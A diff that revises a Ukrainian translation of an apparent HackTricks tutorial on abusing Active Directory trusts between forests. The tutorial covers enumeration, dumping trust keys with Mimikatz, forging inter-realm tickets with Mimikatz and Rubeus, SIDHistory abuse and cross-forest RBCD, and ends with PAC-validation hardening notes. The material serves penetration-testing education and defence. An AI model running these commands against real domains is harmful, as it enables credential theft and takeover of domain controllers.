@@ -1,12 +1,13 @@
-# External Forest Domain - OneWay (Inbound) або двонапрямний
+# <span class="translation-source-anchor" id="external-forest-domain---oneway-inbound-or-bidirectional"></span>Зовнішній лісовий домен — односторонній (вхідний) або двосторонній
 
 {{#include ../../banners/hacktricks-training.md}}
 
-У цьому сценарії зовнішній домен довіряє вам (або ви довіряєте один одному), тому ви можете отримати певний рівень доступу до нього.
+У цьому сценарії зовнішній домен довіряє вам (або ви довіряєте один одному), тож ви можете отримати певний доступ до нього.
 
-## Перерахування
+## <span class="translation-source-anchor" id="enumeration"></span>Розвідка
 
-Перш за все, потрібно **перерахувати** **trust**:
+Перш за все, потрібно **перерахувати** **довіру**:
+
 ```bash
 Get-DomainTrust
 SourceName      : a.domain.local   --> Current domain
@@ -31,7 +32,7 @@ GroupDistinguishedName  : CN=Administrators,CN=Builtin,DC=domain,DC=external
 MemberDomain            : domain.external
 MemberName              : S-1-5-21-3263068140-2042698922-2891547269-1133
 MemberDistinguishedName : CN=S-1-5-21-3263068140-2042698922-2891547269-1133,CN=ForeignSecurityPrincipals,DC=domain,
-DC=external
+                          DC=external
 
 # Get name of the principal in the current domain member of the cross-domain group
 ConvertFrom-SID S-1-5-21-3263068140-2042698922-2891547269-1133
@@ -59,44 +60,51 @@ IsDomain     : True
 # Additional trust hygiene checks (AD RSAT / AD module)
 Get-ADTrust -Identity domain.external -Properties SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation,ForestTransitive
 ```
-> `SelectiveAuthentication`/`SIDFiltering*` дають змогу швидко визначити, чи, ймовірно, спрацюють шляхи cross-forest abuse (RBCD, SIDHistory) без додаткових prerequisites.<sup>[[2]](#references)</sup>
 
-Під час попереднього enumeration було виявлено, що користувач **`crossuser`** входить до групи **`External Admins`**, яка має **Admin access** до **DC зовнішнього домену**.
+> `SelectiveAuthentication`/`SIDFiltering*` дають змогу швидко з’ясувати, чи ймовірно спрацюють шляхи зловживання довірою між лісами (RBCD, SIDHistory) без додаткових передумов.<sup>[[2]](#references)</sup>
 
-## Initial Access
+Під час попереднього перерахування виявлено, що користувач **`crossuser`** входить до групи **`External Admins`** , яка має **права адміністратора** на **контролері домену зовнішнього домену**.
 
-Якщо ви **не змогли** знайти жодного **special** доступу свого користувача в іншому домені, ви все одно можете повернутися до AD Methodology і спробувати виконати **privesc від непривілейованого користувача** (наприклад, за допомогою kerberoasting):
+## <span class="translation-source-anchor" id="initial-access"></span>Початковий доступ
 
-Ви можете використовувати **Powerview functions**, щоб **enumerate** **інший домен**, використовуючи параметр `-Domain`, як у:
+Якщо вам **не вдалося** знайти **особливих** прав доступу вашого користувача в іншому домені, ви все ще можете повернутися до методології AD і спробувати **підвищити привілеї від непривілейованого користувача** (наприклад, за допомогою Kerberoasting):
+
+Щоб **перерахувати** **інший домен** , можна скористатися **функціями Powerview** із параметром `-Domain`, як-от:
+
 ```bash
 Get-DomainUser -SPN -Domain domain_name.local | select SamAccountName
 ```
+
+
 {{#ref}}
 ./
 {{#endref}}
 
-## Імітація особи
+## <span class="translation-source-anchor" id="impersonation"></span>Імперсонація
 
-### Вхід
+### <span class="translation-source-anchor" id="logging-in"></span>Вхід у систему
 
-Використовуючи звичайний метод із обліковими даними користувача, який має доступ до зовнішнього домену, ви повинні отримати доступ до нього:
+Використовуючи звичайний спосіб із обліковими даними користувача, який має доступ до зовнішнього домену, ви маєте отримати доступ до:
+
 ```bash
 Enter-PSSession -ComputerName dc.external_domain.local -Credential domain\administrator
 ```
-### SID History Abuse
 
-Ви також можете зловживати [**SID History**](sid-history-injection.md) через forest trust.
+### <span class="translation-source-anchor" id="sid-history-abuse"></span>Зловживання історією SID
 
-Якщо користувача мігровано **з одного forest до іншого**, а **SID Filtering не увімкнено**, стає можливим **додати SID з іншого forest**, і цей **SID** буде **додано до токена користувача** під час автентифікації **через trust**.
+Ви також можете зловживати [**історією SID**](sid-history-injection.md) у межах довіри між лісами.
+
+Якщо користувача перенесено **з одного лісу до іншого** , а **фільтрацію SID не ввімкнено**, стає можливим **додати SID з іншого лісу**, і цей **SID** буде **додано** до **токена користувача** під час автентифікації **через довірчі відносини**.
 
 > [!WARNING]
-> Нагадуємо, що отримати signing key можна за допомогою
+> Нагадаємо: ключ підпису можна отримати за допомогою
 >
 > ```bash
 > Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.domain.local
 > ```
 
-Ви можете **підписати за допомогою** **trusted** key **TGT, що імітує** користувача поточного домену.
+Ви можете **підписати** **TGT, що видає себе за** користувача поточного домену, за допомогою **довіреного** ключа.
+
 ```bash
 # Get a TGT for the cross-domain privileged user to the other domain
 Invoke-Mimikatz -Command '"kerberos::golden /user:<username> /domain:<current domain> /SID:<current domain SID> /rc4:<trusted key> /target:<external.domain> /ticket:C:\path\save\ticket.kirbi"'
@@ -107,7 +115,9 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
-### Повний спосіб імперсонації користувача
+
+### <span class="translation-source-anchor" id="full-way-impersonating-the-user"></span>Повний спосіб імперсонації користувача
+
 ```bash
 # Get a TGT of the user with cross-domain permissions
 Rubeus.exe asktgt /user:crossuser /domain:sub.domain.local /aes256:70a673fa756d60241bd74ca64498701dbb0ef9c5fa3a93fe4918910691647d80 /opsec /nowrap
@@ -121,9 +131,11 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
-### Cross-forest RBCD, коли ви контролюєте обліковий запис комп'ютера в довіреному лісі (без SID filtering / selective auth)
 
-Якщо ваш foreign principal (FSP) надає вам членство в групі, яка може записувати об'єкти комп'ютерів у довіреному лісі (наприклад, `Account Operators` або спеціальна provisioning group), ви можете налаштувати **Resource-Based Constrained Delegation** на цільовому хості цього лісу та імперсонувати будь-якого користувача в ньому:
+### <span class="translation-source-anchor" id="cross-forest-rbcd-when-you-control-a-machine-account-in-the-trusting-forest-no-sid-filtering--selective-auth"></span>RBCD між лісами, якщо ви контролюєте обліковий запис комп’ютера в довіряючому лісі (без фільтрації SID / вибіркової автентифікації)
+
+Якщо ваш зовнішній принципал безпеки (FSP) входить до групи, яка може записувати об’єкти комп’ютерів у довіряючому лісі (наприклад, `Account Operators` або спеціальна група підготовки ресурсів), ви можете налаштувати **делегування з обмеженням на основі ресурсів** на цільовому хості цього лісу й імперсонувати будь-якого користувача в ньому:
+
 ```bash
 # 1) From the trusted domain, create or compromise a machine account (MYLAB$) you control
 # 2) In the trusting forest (domain.external), set msDS-AllowedToAct on the target host for that account
@@ -134,15 +146,16 @@ Set-DomainObject victim-host$ -Set @{'msds-allowedtoactonbehalfofotheridentity'=
 # 3) Use the inter-forest TGT to perform S4U to victim-host$ and get a CIFS ticket as DA of the trusting forest
 Rubeus.exe s4u /ticket:interrealm_tgt.kirbi /impersonate:EXTERNAL\Administrator /target:victim-host.domain.external /protocol:rpc
 ```
-Це працює лише тоді, коли **SelectiveAuthentication вимкнено**, а **SID filtering** не видаляє ваш SID, що використовується для керування. Це швидкий шлях латерального переміщення, який не потребує підроблення SIDHistory і часто не враховується під час перевірки trust.<sup>[[2]](#references)</sup>
 
-### Посилення перевірки PAC
+Це працює лише тоді, коли **SelectiveAuthentication вимкнено** , а **фільтрація SID** не відкидає SID, який ви контролюєте. Це швидкий шлях горизонтального переміщення, що дає змогу не підробляти SIDHistory; його часто не помічають під час перевірки довірчих відносин.<sup>[[2]](#references)</sup>
 
-Оновлення перевірки підпису PAC для **CVE-2024-26248**/**CVE-2024-29056** додають вимогу підписування для міжлісових квитків. У **Compatibility mode** підроблені міжреальнісні PAC/SIDHistory/S4U-шляхи все ще можуть працювати на невиправлених DC. У **Enforcement mode** непідписані або змінені дані PAC, що проходять через forest trust, відхиляються, якщо ви також не маєте ключа trust цільового forest. Registry overrides (`PacSignatureValidationLevel`, `CrossDomainFilteringLevel`) можуть послабити цей захист, поки вони залишаються доступними.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="pac-validation-hardening"></span>Посилення перевірки PAC
+
+Оновлення перевірки підпису PAC для **CVE-2024-26248**/**CVE-2024-29056** запроваджують обов’язкову перевірку підпису для квитків між лісами. У **режимі сумісності** підроблені міжлісові шляхи PAC/SIDHistory/S4U можуть і далі працювати на неоновлених контролерах домену. У **режимі примусового застосування** непідписані або змінені дані PAC, що проходять через довірчі відносини між лісами, відхиляються, якщо у вас також немає ключа довірчих відносин цільового лісу. Перевизначення в реєстрі (`PacSignatureValidationLevel`, `CrossDomainFilteringLevel`) можуть послабити цей захист, поки вони доступні.<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [Microsoft KB5037754 – зміни перевірки PAC для CVE-2024-26248 і CVE-2024-29056](https://support.microsoft.com/en-au/topic/how-to-manage-pac-validation-changes-related-to-cve-2024-26248-and-cve-2024-29056-6e661d4f-799a-4217-b948-be0a1943fef1)
-- [2] [Специфікація MS-PAC – SID filtering і деталі трансформації claims](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
+- [1] [Microsoft KB5037754 — зміни перевірки PAC для CVE-2024-26248 і CVE-2024-29056](https://support.microsoft.com/en-au/topic/how-to-manage-pac-validation-changes-related-to-cve-2024-26248-and-cve-2024-29056-6e661d4f-799a-4217-b948-be0a1943fef1)
+- [2] [Специфікація MS-PAC — подробиці фільтрації SID і перетворення тверджень](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
 
 {{#include ../../banners/hacktricks-training.md}}
